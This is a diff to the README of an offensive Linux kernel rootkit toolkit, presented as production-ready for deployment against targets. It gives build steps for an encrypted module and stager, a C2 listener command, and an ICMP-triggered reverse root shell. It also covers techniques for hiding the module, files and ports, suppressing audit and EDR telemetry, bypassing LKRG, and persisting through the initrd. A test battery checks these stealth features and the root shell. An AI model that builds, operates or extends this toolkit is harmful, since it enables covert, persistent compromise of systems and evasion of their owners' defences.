@@ -34,7 +34,7 @@ Production-ready LKM rootkit toolkit: build once, deploy to any target.
 
 **C2 server:**
 - Any host reachable from target
-- `nc` or custom listener on C2_PORT
+- `python3 dist/c2_session.py --listen <C2_PORT>` (framed peer; a plain `nc` cannot complete the handshake)
 
 ## Configuration
 
@@ -63,13 +63,14 @@ BLOB_PATH = /var/lib/.system_cache_data  # Where encrypted blob is deployed
 make release
 ```
 
-Produces in `release/`:
+Produces in `dist/`:
 | File | Purpose |
 |---|---|
 | `blob.bin` | chacha20-encrypted .ko (YARA-proof) |
 | `stager` | Generic blob loader (zero fingerprint) |
 | `loader` | Revshell PTY agent (connects C2 on trigger) |
 | `chacha_tool` | Encrypt/decrypt utility (for debugging) |
+| `c2_session.py` | Framed relay peer (required for the reverse shell) |
 
 ### Cross-kernel build (target kernel ≠ build machine kernel)
 
@@ -170,13 +171,16 @@ sudo -E TRIGGER_SECRET=<32-char secret from config.mk> python3 scripts/trigger.p
 ```
 
 The trigger sends ICMP echo with:
-- Sequence number: derived from `TRIGGER_SECRET` (see `NCH_ICMP_ID` in
-  `make -n`), not a fixed constant.
-- Payload: **chacha20-encrypted** — `[12B nonce][12B ct]`, where the
-  ciphertext decrypts to the build's `ICMP_MAGIC_PAYLOAD` magic (config.mk)
-  + unix timestamp. Requires the same `TRIGGER_SECRET` as the module build.
-  The timestamp window is ±30 seconds (anti-replay); send from a
-  clock-synced machine. No plaintext signature on the wire.
+- ICMP ID: derived from `TRIGGER_SECRET` (`NCH_ICMP_ID`) and rotated
+  hourly; the sequence number is random per probe.
+- The ICMP ID is derived from the secret, never sent as a fixed constant.
+- Payload: **chacha20-encrypted** — `[8B timestamp][12B nonce][12B ct][24B pad]`
+  (116 bytes total), where the ciphertext decrypts to the build's
+  `ICMP_MAGIC_PAYLOAD` magic (config.mk) + the timestamp. Requires the same
+  `TRIGGER_SECRET` as the module build. The window is one-sided: the module
+  accepts `ts <= now && now - ts <= 30`, so the sender's clock must not lag
+  the target (send from a clock-synced machine). No plaintext signature on
+  the wire.
 - Sessions: the target connects back and speaks a TLS-record-shaped prefix
   (`16 03 01 ...`) followed by a nonce handshake; every frame is
   ChaCha20-encrypted with a keyed 8-byte tag, and both sides exchange
@@ -187,7 +191,7 @@ The target's kernel module intercepts this and spawns a PTY root shell that conn
 
 **Verify shell:**
 ```bash
-# In the nc session:
+# In the relay session (stdin is forwarded to the target PTY):
 id -u        # should print 0
 hostname     # target hostname
 ```
@@ -265,11 +269,11 @@ module is loaded — this causes boot hang on some systems.
 - Trigger must be sent as root (raw socket) and from a clock-synced machine
 - Verify `TRIGGER_SECRET` in config.mk matches the module build
 - Verify source IP matches `C2_IP` in config.mk (or run trigger on target itself)
-- Check loader exists at LOADER_PATH from config.mk
+- Check the stager/blob paths (STAGER_PATH/BLOB_PATH in config.mk) and that the initrd carries the loader
 
 
 **Reverse shell doesn't connect:**
-- Check C2 listener is running: `c2_session.py 443`
+- Check C2 listener is running: `python3 dist/c2_session.py --listen 443`
 - Check C2_IP in config.mk matches your listener
 - Check C2_PORT matches
 - Note: module blocks new binds on hidden port — use a different port for testing if needed
@@ -341,31 +345,34 @@ cd /tmp/singularity
 bash test/matrix/battery.sh
 ```
 
-Runs 17 checks (C1–C17) against the loaded module:
+Runs 23 assertions across C1–C19 (some checks emit two) against the loaded module:
 
 | Check | What it verifies |
 |-------|-----------------|
-| C1 | Module hidden from `/proc/modules` and `lsmod` |
-| C2 | Module hidden from `/sys/module/` |
-| C3 | Blob path ENOENT via `stat` |
-| C4 | Blob path ENOENT via `ls` |
-| C5 | Stager path hidden |
-| C6 | Loader path hidden |
-| C7 | `/proc/kallsyms` symbols zeroed |
-| C8 | `enabled_functions` tramp lines filtered |
-| C9 | auditd `finit_module` event suppressed |
-| C10 | ICMP trigger fires (PTY root shell, id -u = 0) |
-| C11 | Netlink filter active (module load events blocked) |
-| C12 | bind :C2_PORT → EADDRINUSE |
-| C13 | LKRG bypass — no violation logged |
-| C14 | BPF ring-buffer telemetry filtered (Falco/Tracee) |
-| C15 | Persistence hook present in initrd/dracut/systemd |
-| C16 | ftrace integrity check (ksentinel coexistence) |
-| C17 | `fh_install_hooks_optional` partial-install safe |
+| C1 | Artifacts present (fresh dir, or module already armed from initrd) |
+| C2 | Fresh `insmod` (skipped when the initrd module is already armed) |
+| C3 | Module hidden from `/proc/modules` and `lsmod` |
+| C4 | Module hidden from `/sys/module/` |
+| C5 | `/proc/kallsyms` symbols zeroed |
+| C6 | Hidden file absent from readdir, control file visible |
+| C7 | `stat` ENOENT on hidden path, control stat OK |
+| C8 | ICMP trigger → encrypted relay PTY, `id -u` = 0 |
+| C9 | kill -59 no-privesc |
+| C10 | 0 oops in dmesg |
+| C11 | taint = 0 |
+| C12 | tracefs readable |
+| C13 | Hidden C2 port filtered from `/proc/net/tcp` and `ss`, control port visible |
+| C14 | ftrace liveness, AFF plausible, `tracing_on` roundtrip |
+| C15 | initrd `stat` camouflage (ino/size/ctime-ns/dev) + fstat agrees |
+| C16 | `io_uring_setup` → ENOSYS while armed (n/a < 5.1) |
+| C17 | Unlock token exposes artifacts, hidden again on removal |
+| C18 | taint still 0 after late phases |
+| C19 | Uninstall idempotency + initrd free of payload (opt-in) |
 
-**C16 and C17 are marked n/a on kernels < 4.17** (kprobe backend; ftrace not used).
-All 17 checks pass on 4 Proxmox test cells at 17/17 (persistence loaded, insmod rc=1
-indicates module already running — expected).
+**C16 is n/a below 5.1** (io_uring absent); C17 requires the tkprobe/stat spoof
+(>=4.17). All 23 assertions pass on the 6.8 cell (see
+`test/matrix/6.8/battery-final-23of23.log`); persistence-loaded cells skip the
+fresh-insmod check by design.
 
 ```
 
@@ -374,7 +381,7 @@ indicates module already running — expected).
 
 Toolkit v7 builds and runs on kernel 6.1.0-54-cloud-amd64 (full-feature, no OFF switches):
 
-- `make release RELEASE_ALLOW_DEFAULT=1` → all 4 artifacts, rc=0
+- `make release RELEASE_ALLOW_DEFAULT=1` → all 5 artifacts, rc=0
 - insmod rc=0, self-hide at +5s (`/proc/modules` 0, taint 0, kallsyms clean)
 - pattern hiding verified (ls/stat/ENOENT)
 - **ICMP trigger → PTY root shell verified end-to-end** (`id -u` = 0, `PTY_OK`), 0 oops
